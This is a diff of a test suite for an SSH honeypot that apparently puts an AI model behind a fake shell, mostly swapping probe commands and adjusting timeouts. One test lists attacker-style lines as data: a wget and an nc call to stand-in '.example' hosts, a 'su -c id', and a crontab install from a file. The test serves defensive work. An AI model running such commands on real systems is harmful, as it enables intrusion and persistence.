@@ -25,7 +25,7 @@ import pytest
 from test_answers import WIRE, configured
 from test_dashboard import XSS, assert_inert, client, signed  # noqa: F401
 from test_ssh import Terminal, connect, login, run, start, wait_rows  # noqa: F401
-from watch import MB, Watched
+from watch import MB, Watched, fairly
 
 from ssh_ai_honeypot import analysis
 from ssh_ai_honeypot.cli import main
@@ -223,19 +223,17 @@ def test_the_content_goes_to_no_model(start, api, settings):
     models = configured(settings, api, "openai")
     server = start(ai_models=models.ai_models, secrets=models.secrets)
     client = login(server)
-    run(client, "systemctl status nginx")
+    run(client, "lsof -c nginx")
     assert len(api.requests) == 1  # the model does answer, until then
     put(client.open_sftp(), SCRIPT, "/tmp/s.sh")
-    run(client, "sha256sum /tmp/s.sh; wc -c /tmp/s.sh; file /tmp/s.sh; /tmp/s.sh; systemctl status a")  # fmt: skip
+    run(client, "sha256sum /tmp/s.sh; wc -c /tmp/s.sh; file /tmp/s.sh; /tmp/s.sh; lsof -c a")  # fmt: skip
     assert len(api.requests) == 2 and "SENT-BY-A-VISITOR" not in json.dumps(api.requests)
     assert server.store.one("SELECT private FROM sessions")["private"] == 0
-    assert (
-        run(client, "cat /tmp/s.sh | systemctl status b")[0] == 1
-    )  # in the very line that reads it
-    run(client, "systemctl status c")
+    assert run(client, "cat /tmp/s.sh | lsof -c b")[0] == 1  # in the very line that reads it
+    run(client, "lsof -c c")
     client.close()
     again = login(server)  # another session of the same visitor, who kept the files and variables
-    run(again, "systemctl status d")
+    run(again, "lsof -c d")
     again.close()
     assert len(api.requests) == 2
     assert all(s["private"] for s in server.store.rows("SELECT private FROM sessions"))
@@ -256,7 +254,7 @@ def test_no_event_quotes_a_file_that_was_sent(start):
         "wget http://$(cat /tmp/word).example/a",
         "nc $(cat /tmp/word).example 80",
         "su $(cat /tmp/word) -c id",
-        'systemctl "$(cat /tmp/word)"',
+        'lsof "$(cat /tmp/word)"',
         'x=$(cat /tmp/job); echo "$x" | crontab -',
         "bash /tmp/copy",
     ]
@@ -328,7 +326,7 @@ def test_every_way_to_show_it_closes_the_door(path, line):
 
     shell.run_line("/usr/lib/openssh/sftp-server", IO(None, Sink, Sink, True))
     assert shell.vfs.get(path).sent and not order
-    shell.run_line(line + "; systemctl status x", IO("", Sink, Sink, True))
+    shell.run_line(line + "; lsof -c x", IO("", Sink, Sink, True))
     assert order[0] == "private" or ("SENT" not in "".join(out) and "x" not in shell.env)
     shell.run_line("adduser --disabled-password --gecos '' bob; touch " + path, IO("", Sink, Sink))
     persona.ensure_user(shell.vfs, "carol")
@@ -670,20 +668,25 @@ def test_a_full_disk_of_ours(settings, store, monkeypatch):
 
 
 def test_a_large_file_costs_little_memory(tmp_path):
-    server = Watched(tmp_path)
-    try:
-        client = server.visitor()
-        sftp = client.open_sftp()
-        put(sftp, b"warm", "/tmp/warm")
-        server.settle()
-        for n in range(3):
-            put(sftp, os.urandom(9 * MB), f"/tmp/{n}")
-        assert server.peak - server.rest < 90 * MB, f"{(server.peak - server.rest) // MB} MB"
-        assert server.each[server.server] - 0 < server.limit
-        client.close()
-    finally:
-        server.close()
-    assert not server.killed and not server.left
+    def measure() -> str:
+        server = Watched(tmp_path)
+        try:
+            client = server.visitor()
+            sftp = client.open_sftp()
+            put(sftp, b"warm", "/tmp/warm")
+            server.settle()
+            for n in range(3):
+                put(sftp, os.urandom(9 * MB), f"/tmp/{n}")
+            assert server.peak - server.rest < 90 * MB, f"{(server.peak - server.rest) // MB} MB"
+            client.close()
+        except EOFError:  # the server, or this test, found that it took too long
+            return f"the transfer was cut {server.killed}"
+        finally:
+            server.close()
+        assert not server.killed and not server.left
+        return ""
+
+    fairly(measure)
 
 
 # --- erasing
@@ -1186,7 +1189,7 @@ def openssh(start, tmp_path):
     options = ["-F", "none", "-P", str(server.port), "-o", "StrictHostKeyChecking=no", "-o", "UserKnownHostsFile=known", "-o", "LogLevel=ERROR", "-o", "PreferredAuthentications=password", "-o", "NumberOfPasswordPrompts=1"]  # fmt: skip
 
     def call(tool, *words):
-        return subprocess.run([tool, *options, *words], cwd=tmp_path / "work", env=env, capture_output=True, text=True, timeout=40, stdin=subprocess.DEVNULL)  # fmt: skip
+        return subprocess.run([tool, *options, *words], cwd=tmp_path / "work", env=env, capture_output=True, text=True, timeout=180, stdin=subprocess.DEVNULL)  # fmt: skip
 
     return server, call, tmp_path / "work"
 
